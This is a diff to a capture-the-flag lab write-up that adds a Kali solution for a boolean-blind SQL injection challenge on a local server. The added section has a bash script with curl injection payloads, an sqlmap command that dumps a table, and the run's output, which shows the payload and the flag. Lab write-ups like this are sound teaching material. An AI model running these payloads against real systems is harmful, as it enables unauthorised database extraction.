@@ -148,6 +148,42 @@ python3 blind_extractor.py "http://localhost:5000/blind/check?username=admin' AN
   --expr "(SELECT secret FROM vault)" --true-if-contains '"available":false'
 ```
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s09 -->
+_File: `challenges/web/scripts/lab/solves/s09_blind.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 09 Boolean-blind SQL injection from a Kali terminal: see the TRUE/FALSE difference with curl, then sqlmap -technique=B.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+U=http://localhost:5000/blind/check
+curl -s -G $U --data-urlencode "username=admin' AND 1=1-- -"; echo "   <- TRUE"
+curl -s -G $U --data-urlencode "username=admin' AND 1=2-- -"; echo "   <- FALSE"
+sqlmap -u "$U?username=admin" -p username --batch --dbms=sqlite --technique=B --dump -T vault --flush-session \
+  --output-dir /tmp/wk/sqlmap --disable-coloring 2>&1 | grep -E 'Type:|Payload:|retrieved: FLAG' | tee /tmp/wk/w09
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w09 | head -1)"
+```
+<!-- END demo-kali s09 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s09 -->
+```text
+$ bash solves/s09_blind.sh
+{"available":false}
+   <- TRUE
+{"available":true}
+   <- FALSE
+    Type: boolean-based blind
+    Payload: username=admin' AND 9306=9306 AND 'qxFN'='qxFN
+[13:10:18] [INFO] retrieved: FLAG{one_bit_at_a_time}
+[+] FLAG: FLAG{one_bit_at_a_time}
+```
+<!-- END demo-kali-output s09 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
